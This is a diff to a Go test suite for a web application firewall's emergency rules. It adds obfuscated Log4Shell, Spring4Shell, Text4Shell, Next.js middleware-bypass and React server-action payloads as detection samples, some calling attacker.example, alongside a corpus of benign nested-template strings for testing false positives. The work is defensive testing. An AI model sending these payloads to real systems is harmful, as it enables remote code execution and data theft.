@@ -18,7 +18,12 @@ const emergencyLibraryPath = "../../deploy/waf-emergency/library.json"
 
 func loadEmergencyLibrary(t testing.TB) api.EdgeWAFEmergencyRuleSet {
 	t.Helper()
-	raw, err := os.ReadFile(emergencyLibraryPath)
+	return loadEmergencyLibraryFrom(t, emergencyLibraryPath)
+}
+
+func loadEmergencyLibraryFrom(t testing.TB, path string) api.EdgeWAFEmergencyRuleSet {
+	t.Helper()
+	raw, err := os.ReadFile(path)
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -111,11 +116,22 @@ func emergencyLibraryAttacks() map[string]emergencyAttack {
 		"log4shell nested lookup": {emergencySample(nil, "/search?q="+q("${${lower:j}ndi:ldap://x/a}"), ""), "GM-0001"},
 		"log4shell json body":     {jsonSample("/api/login", `{"username":"${jndi:rmi://x/a}"}`), "GM-0001"},
 		"log4shell cookie":        {emergencySample(map[string]string{"Cookie": "session=${jndi:dns://x}"}, "/", ""), "GM-0001"},
-		"spring4shell":            {emergencySample(nil, "/greeting", "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di&x=1"), "GM-0002"},
-		"spring4shell query":      {emergencySample(nil, "/greeting?class.module.classLoader.URLs%5B0%5D=0", ""), "GM-0002"},
-		"text4shell":              {emergencySample(nil, "/render?tpl="+q("${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"), ""), "GM-0003"},
-		"text4shell header":       {emergencySample(map[string]string{"X-Template": "${dns:address|attacker.example}"}, "/", ""), "GM-0003"},
-		"next middleware bypass":  {emergencySample(map[string]string{"X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"}, "/admin", ""), "GM-0004"},
+		// Obfuscations Log4j itself unfolds, and escapes the app's own
+		// decoder undoes before the string reaches a logger.
+		"log4shell default lookups": {emergencySample(nil, "/?q="+q("${${::-j}${::-n}${::-d}${::-i}:ldap://x/a}"), ""), "GM-0001"},
+		"log4shell inner default":   {emergencySample(nil, "/?q="+q("${j${::-n}di:ldap://x/a}"), ""), "GM-0001"},
+		"log4shell env default":     {emergencySample(map[string]string{"X-Api-Version": "${${env:NaN:-j}ndi:ldap://x/a}"}, "/", ""), "GM-0001"},
+		"log4shell upper lookups":   {emergencySample(nil, "/?q="+q("${${upper:j}${lower:N}di:ldap://x/a}"), ""), "GM-0001"},
+		"log4shell json escape":     {jsonSample("/api/login", `{"username":"${jndi:ldap://x/a}"}`), "GM-0001"},
+		"log4shell html entity":     {emergencySample(nil, "/c", "comment="+q("$&lbrace;jndi:ldap://x/a}")), "GM-0001"},
+		"log4shell double encoded":  {emergencySample(nil, "/?q=%2524%257Bjndi:ldap://x/a%257D", ""), "GM-0001"},
+		"text4shell url lookup":     {emergencySample(nil, "/render?tpl="+q("${url:UTF-8:https://attacker.example/x}"), ""), "GM-0003"},
+		"text4shell json escape":    {jsonSample("/render", `{"tpl":"${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"}`), "GM-0003"},
+		"spring4shell":              {emergencySample(nil, "/greeting", "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di&x=1"), "GM-0002"},
+		"spring4shell query":        {emergencySample(nil, "/greeting?class.module.classLoader.URLs%5B0%5D=0", ""), "GM-0002"},
+		"text4shell":                {emergencySample(nil, "/render?tpl="+q("${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"), ""), "GM-0003"},
+		"text4shell header":         {emergencySample(map[string]string{"X-Template": "${dns:address|attacker.example}"}, "/", ""), "GM-0003"},
+		"next middleware bypass":    {emergencySample(map[string]string{"X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"}, "/admin", ""), "GM-0004"},
 		"react2shell multipart": {multipartSample(map[string]string{"Next-Action": "x"}, "/", "----WebKitFormBoundaryx8jO2oVc6SWP3Sad",
 			[][2]string{{"0", rscBody}, {"1", `"$@0"`}}), "GM-0005"},
 	}
@@ -138,5 +154,19 @@ func emergencyLibraryBenign() map[string]gateway.WAFSample {
 		"react action":        multipartSample(map[string]string{"Next-Action": "7f3a"}, "/", "----b", [][2]string{{"1_name", "Ada"}, {"0", `["$K1"]`}}),
 		"json money":          jsonSample("/api/orders", `{"items":[{"sku":"A-100","price":"$12:99"}],"note":"$1 off: constructor sets"}`),
 		"url in query":        emergencySample(nil, "/go?next="+q("https://example.com/a?b=c#d"), ""),
+		// Code and config users paste into chat, paste and config apps
+		// nest ${...${...}} without any Log4j lookup (scripts/waf-fp-corpus).
+		"shell nested default": jsonSample("/api/chat", `{"content":"PORT=${PORT:-${DEFAULT_PORT}}"}`),
+		"shell array index":    emergencySample(nil, "/paste", "content="+q(`echo "${arr[${i}]}"`)),
+		"compose image":        emergencySample(nil, "/search?q="+q("image: ${REGISTRY:-${DEFAULT_REGISTRY}}/web:${TAG:-latest}"), ""),
+		"shell env default":    jsonSample("/api/chat", `{"content":"APP_ENV=${APP_ENV:-${ENV:-dev}}"}`),
+		"makefile nested":      emergencySample(nil, "/paste", "content="+q("OUT=${BUILD_DIR}/${${NAME}_VERSION}")),
+		"js nested template":   jsonSample("/api/chat", "{\"content\":\"const l = `${user ? `${user.first}` : 'guest'}`\"}"),
+		"spring nested":        emergencySample(nil, "/paste", "content="+q("app.base=${APP_BASE:${server.url}}")),
+		"spring url default":   jsonSample("/api/config", `{"line":"spring.datasource.url=${url:jdbc:postgresql://localhost/app}"}`),
+		"grafana url variable": emergencySample(nil, "/d?panel="+q("${url:raw}/dashboards"), ""),
+		// React escapes a string that starts with $ as $$: never a reference.
+		"react escaped string": multipartSample(map[string]string{"Next-Action": "7f3a"}, "/", "----b", [][2]string{{"0", `["$$1:constructor"]`}}),
+		"react path reference": jsonSample("/", `[{"a":{"constructor":{"name":"Grace"}},"b":"$0:0:a","c":"$0:0:a:constructor"}]`),
 	}
 }
